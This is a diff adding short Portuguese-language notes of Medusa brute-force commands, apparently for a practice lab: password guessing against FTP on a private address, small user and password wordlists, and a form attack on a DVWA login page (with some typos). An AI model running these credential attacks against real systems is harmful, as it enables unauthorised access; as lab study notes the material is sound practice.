@@ -1,0 +1,11 @@
+# brute force do ftp
+medusa -h 10.0.0.218 -U users.txt -P pass.txt -M ftp -t 6
+
+# criação de wordlists
+wordlist de usuarios
+echo -e "users\nmsfadmin\nadmin\nroot" > users.txt
+wordlist de senhas
+echo -e "123456\npassword\nqwerty\nmsfadmin" > pass.txt
+
+# brute force do site DVWA
+medusa -h 10.0.0.218 -U users.txt -P pass.txt -M http \ -m PAGE:'/dvwa/login.pqp' \ -m FORM:'username=^USER^&password=^pass^&Login=Login' \ -m 'FAIL=Login failed' -t 6
